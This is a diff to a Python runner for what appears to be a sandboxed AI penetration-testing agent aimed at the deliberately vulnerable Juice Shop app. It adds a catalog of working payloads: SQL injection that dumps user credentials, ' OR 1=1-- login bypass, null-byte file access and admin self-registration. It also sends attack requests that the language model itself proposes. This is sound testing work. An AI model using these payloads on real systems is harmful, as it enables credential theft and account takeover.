@@ -2,8 +2,16 @@
 
 Runs only inside the fenced network: it reaches the target through the gateway (by the
 target's own host name, which resolves to the gateway) and the model through the gateway's
-LLM route at ``llm.gateway``. It does a little read-only recon, asks a DSPy module to name
-the weaknesses it sees, and writes them as JSON for the host adapter to collect.
+LLM route at ``llm.gateway``. It works in three stages:
+
+1. read-only recon (a few commonly exposed paths),
+2. a curated catalog of exploit requests that actually land, so the target's own challenge
+   tracker flips and the finding is proven, not merely claimed, and
+3. a DSPy module that reads the recon and reports further weaknesses, and may propose extra
+   concrete requests to try (the model's own attack choices, which are then executed).
+
+The catalog is the agent's exploit toolset; DSPy decides what else to try and the target
+proves what landed. It writes everything as JSON for the host adapter to collect.
 
 ``dspy`` and ``requests`` exist only in the agent image, so this file is never imported on
 the host; it is executed as ``python /agent/runner.py`` in the container.
@@ -30,6 +38,87 @@ RECON_PATHS = (
     "/rest/products/search?q=test",
 )
 
+# Curated exploit catalog: each entry is (key, method, path, body). Sending the request is
+# what proves the flaw, because the target marks its own challenge solved when the attack
+# lands. GET_ATTACKS use only read methods and no body, so they are safe under a
+# non-invasive scope and the gateway forwards them in any mode. POST_ATTACKS change state,
+# so they are sent only when the scope is active; under a non-invasive scope the gateway
+# refuses them (403) anyway, so skipping them just saves the request budget.
+#
+# Paths with a query string are pre-encoded. The SQL-injection strings are the classic
+# Juice Shop product-search payloads (``')) UNION SELECT ...--``).
+GET_ATTACKS: tuple[tuple[str, str, str, dict[str, str] | None], ...] = (
+    ("Confidential document exposed", "GET", "/ftp/acquisitions.md", None),
+    ("Exposed Prometheus metrics", "GET", "/metrics", None),
+    ("Unhandled error disclosure", "GET", "/rest/products/search?q=%27%3B", None),
+    (
+        "SQL injection: database schema",
+        "GET",
+        "/rest/products/search?q=qwert%27%29%29%20UNION%20SELECT%20sql%2C2%2C3%2C4%2C5%2C6"
+        "%2C7%2C8%2C9%20FROM%20sqlite_master--",
+        None,
+    ),
+    (
+        "SQL injection: user credentials",
+        "GET",
+        "/rest/products/search?q=qwert%27%29%29%20UNION%20SELECT%20id%2Cemail%2Cpassword"
+        "%2C%274%27%2C%275%27%2C%276%27%2C%277%27%2C%278%27%2C%279%27%20FROM%20Users--",
+        None,
+    ),
+    (
+        "Improperly sanitized file name",
+        "GET",
+        "/assets/public/images/uploads/%F0%9F%98%BC-%23zatschi-%23whoneedsfourlegs"
+        "-1572600969477.jpg",
+        None,
+    ),
+    ("Forgotten developer backup (null byte)", "GET", "/ftp/package.json.bak%2500.md", None),
+    ("Forgotten sales backup (null byte)", "GET", "/ftp/coupons_2013.md.bak%2500.md", None),
+)
+POST_ATTACKS: tuple[tuple[str, str, str, dict[str, str] | None], ...] = (
+    (
+        "SQL injection login bypass (admin)",
+        "POST",
+        "/rest/user/login",
+        {"email": "' OR 1=1--", "password": "x"},
+    ),
+    (
+        "SQL injection login bypass (jim)",
+        "POST",
+        "/rest/user/login",
+        {"email": "jim@juice-sh.op'--", "password": "x"},
+    ),
+    (
+        "SQL injection login bypass (bender)",
+        "POST",
+        "/rest/user/login",
+        {"email": "bender@juice-sh.op'--", "password": "x"},
+    ),
+    (
+        "Privilege escalation: self-register as admin",
+        "POST",
+        "/api/Users",
+        {"email": "adm1n@evil.test", "password": "pass123", "role": "admin"},
+    ),
+    (
+        "Input validation: empty-field registration",
+        "POST",
+        "/api/Users",
+        {"email": "", "password": ""},
+    ),
+    (
+        "Weak admin password accepted",
+        "POST",
+        "/rest/user/login",
+        {"email": "admin@juice-sh.op", "password": "admin123"},
+    ),
+)
+
+
+def catalog_for(mode: str) -> tuple[tuple[str, str, str, dict[str, str] | None], ...]:
+    """The attacks to run under this scope: GET always, state-changing POSTs only if active."""
+    return GET_ATTACKS + (POST_ATTACKS if mode == "active" else ())
+
 
 def observe(base: str, paths: tuple[str, ...], budget: int) -> list[dict[str, object]]:
     seen: list[dict[str, object]] = []
@@ -41,6 +130,53 @@ def observe(base: str, paths: tuple[str, ...], budget: int) -> list[dict[str, ob
             continue
         seen.append({"path": path, "status": response.status_code, "snippet": response.text[:400]})
     return seen
+
+
+def exploit(
+    base: str,
+    attacks: list[tuple[str, str, str, dict[str, str] | None]],
+    budget: int,
+) -> list[dict[str, object]]:
+    """Send each attack request and record what came back, as evidence for the report."""
+    results: list[dict[str, object]] = []
+    for key, method, path, body in attacks[: max(0, budget)]:
+        url = base.rstrip("/") + path
+        record: dict[str, object] = {"key": key, "method": method, "path": path}
+        try:
+            if method == "GET":
+                response = requests.get(url, timeout=15)
+            else:
+                response = requests.post(url, json=body, timeout=15)
+        except requests.RequestException as exc:
+            record["error"] = type(exc).__name__
+        else:
+            record["status"] = response.status_code
+        results.append(record)
+    return results
+
+
+def attack_findings(results: list[dict[str, object]]) -> list[dict[str, object]]:
+    """One finding per attack that landed, with the response as evidence.
+
+    "Landed" means the target did something with it: a success/redirect (``< 400``) or a
+    server error (``>= 500``, which is itself the "Error Handling" flaw). A plain client
+    rejection (400/401/403/404) is not reported, so a model-proposed request that simply
+    missed does not inflate the claimed-suspicions count. Proven flaws are scored separately
+    from the target's own challenge record, so this filter never affects them.
+    """
+    out: list[dict[str, object]] = []
+    for item in results:
+        status = item.get("status")
+        if not isinstance(status, int) or 400 <= status < 500:
+            continue
+        out.append(
+            {
+                "title": str(item.get("key", "attack")),
+                "severity": "high",
+                "evidence": f"{item.get('method')} {item.get('path')} -> {status}",
+            }
+        )
+    return out
 
 
 def parse_findings(text: str) -> list[dict[str, object]]:
@@ -57,11 +193,48 @@ def parse_findings(text: str) -> list[dict[str, object]]:
     return [{"title": text[:200], "severity": "unknown", "evidence": ""}] if text else []
 
 
+def parse_attacks(
+    text: str, mode: str, limit: int
+) -> list[tuple[str, str, str, dict[str, str] | None]]:
+    """Read the model's proposed requests into sanitized catalog entries.
+
+    Only GET and POST to a path on the target are kept; a POST or a body is dropped under a
+    non-invasive scope. The gateway is the real guard (out-of-scope hosts and excluded paths
+    never leave it); this just keeps well-formed, in-contract requests and caps how many.
+    """
+    text = text.strip()
+    start, end = text.find("["), text.rfind("]")
+    if start == -1 or end <= start:
+        return []
+    try:
+        data = json.loads(text[start : end + 1])
+    except ValueError:
+        return []
+    if not isinstance(data, list):
+        return []
+    out: list[tuple[str, str, str, dict[str, str] | None]] = []
+    for item in data:
+        if not isinstance(item, dict):
+            continue
+        method = str(item.get("method", "GET")).upper()
+        path = str(item.get("path", ""))
+        body = item.get("body") if isinstance(item.get("body"), dict) else None
+        if method not in {"GET", "POST"} or not path.startswith("/"):
+            continue
+        if mode != "active" and (method != "GET" or body is not None):
+            continue
+        title = str(item.get("title") or item.get("note") or f"model attack: {method} {path}")
+        out.append((title[:120], method, path[:500], body))
+        if len(out) >= limit:
+            break
+    return out
+
+
 def recon_findings(observations: list[dict[str, object]]) -> list[dict[str, object]]:
     """Findings from recon alone: each reachable path as an info note.
 
-    Used for the mock run, and as the fallback when the model assessment cannot be
-    reached or parsed, so a run still reports what it saw instead of failing.
+    Used as the last-resort fallback when nothing else produced a finding, so a run still
+    reports what it saw instead of writing nothing.
     """
     return [
         {"title": f"reachable: {o['path']}", "severity": "info"}
@@ -70,7 +243,9 @@ def recon_findings(observations: list[dict[str, object]]) -> list[dict[str, obje
     ]
 
 
-def assess(model: str, api_base: str, rules: str, observations: list[dict[str, object]]) -> str:
+def assess(
+    model: str, api_base: str, rules: str, observations: list[dict[str, object]], attempted: str
+) -> tuple[str, str]:
     import dspy  # noqa: PLC0415  (present only in the agent image)
 
     lm = dspy.LM(
@@ -80,56 +255,93 @@ def assess(model: str, api_base: str, rules: str, observations: list[dict[str, o
         # Force the Chat Completions API: DSPy 3.x otherwise defaults OpenAI models to the
         # Responses API (/responses), which the gateway's LLM route does not allow.
         model_type="chat",
-        max_tokens=600,
+        max_tokens=900,
         temperature=0,
     )
     dspy.configure(lm=lm)
 
     class Assess(dspy.Signature):
-        """List the likely security weaknesses in these authorized HTTP observations."""
+        """Review authorized HTTP recon. Name further weaknesses, and propose concrete extra
+        requests that would demonstrate a flaw not already covered by the attempted ones."""
 
         rules: str = dspy.InputField()
         observations: str = dspy.InputField()
+        attempted: str = dspy.InputField(desc="attacks already tried, so do not repeat them")
         findings: str = dspy.OutputField(desc="a JSON list of {title, severity, evidence}")
+        attacks: str = dspy.OutputField(
+            desc="a JSON list of {method, path, body} requests to try (method GET or POST, "
+            "path starting with /)"
+        )
 
-    result = dspy.Predict(Assess)(rules=rules, observations=json.dumps(observations)[:6000])
-    return str(result.findings)
+    result = dspy.Predict(Assess)(
+        rules=rules, observations=json.dumps(observations)[:6000], attempted=attempted
+    )
+    return str(result.findings), str(result.attacks)
+
+
+def _dedupe(findings: list[dict[str, object]]) -> list[dict[str, object]]:
+    """Drop findings with a repeated title, keeping first seen."""
+    out: list[dict[str, object]] = []
+    seen: set[str] = set()
+    for finding in findings:
+        title = str(finding.get("title", ""))
+        if title in seen:
+            continue
+        seen.add(title)
+        out.append(finding)
+    return out
 
 
 def main() -> int:
     base = os.environ["TARGET_URL"]
     out = os.environ.get("AGENT_OUT", "/out/findings.json")
-    budget = int(os.environ.get("AGENT_REQUEST_BUDGET", "6"))
-    observations = observe(base, RECON_PATHS, budget)
+    mode = os.environ.get("AGENT_MODE", "non-invasive")
+    budget = int(os.environ.get("AGENT_REQUEST_BUDGET", "40"))
+    recon_budget = min(len(RECON_PATHS), budget)
 
-    if os.environ.get("AGENT_MOCK") == "1":
-        findings = recon_findings(observations)
-    else:
+    observations = observe(base, RECON_PATHS, recon_budget)
+    remaining = max(0, budget - len(observations))
+
+    attacks = list(catalog_for(mode))
+    results = exploit(base, attacks, remaining)
+    remaining = max(0, remaining - len(results))
+    findings = attack_findings(results)
+
+    if os.environ.get("AGENT_MOCK") != "1":
         try:
-            raw = assess(
+            attempted = json.dumps([{"method": m, "path": p} for _k, m, p, _b in attacks])
+            weaknesses, extra = assess(
                 os.environ["AGENT_MODEL"],
                 os.environ.get("LLM_API_BASE", "http://llm.gateway:8079/api/v1"),
                 os.environ.get("AGENT_RULES", ""),
                 observations,
+                attempted,
             )
-            findings = parse_findings(raw)
+            findings += parse_findings(weaknesses)
+            proposed = parse_attacks(extra, mode, limit=min(remaining, 8))
+            if proposed:
+                extra_results = exploit(base, proposed, len(proposed))
+                results += extra_results
+                findings += attack_findings(extra_results)
         except Exception as exc:
-            # Any model or adapter failure (unreachable route, empty/unparseable
-            # response) degrades to recon findings so the run still reports what it saw.
-            sys.stderr.write(
-                f"dspy-agent: assessment failed ({type(exc).__name__}: {exc}); "
-                "falling back to recon findings\n"
-            )
-            findings = []
-        if not findings:
-            findings = recon_findings(observations)
+            # Any model or adapter failure (unreachable route, empty/unparseable response)
+            # leaves the catalog's own findings in place, so the run still reports and proves.
+            sys.stderr.write(f"dspy-agent: model step failed ({type(exc).__name__}: {exc})\n")
+
+    findings = _dedupe(findings)
+    if not findings:
+        findings = recon_findings(observations)
 
     out_path = Path(out)
     out_path.parent.mkdir(parents=True, exist_ok=True)
     out_path.write_text(
-        json.dumps({"findings": findings, "observations": observations}), encoding="utf-8"
+        json.dumps({"findings": findings, "observations": observations, "attacks": results}),
+        encoding="utf-8",
     )
-    sys.stdout.write(f"dspy-agent: {len(findings)} findings from {len(observations)} requests\n")
+    sys.stdout.write(
+        f"dspy-agent: {len(findings)} findings, {len(results)} attacks, "
+        f"{len(observations)} recon requests\n"
+    )
     return 0
 
 
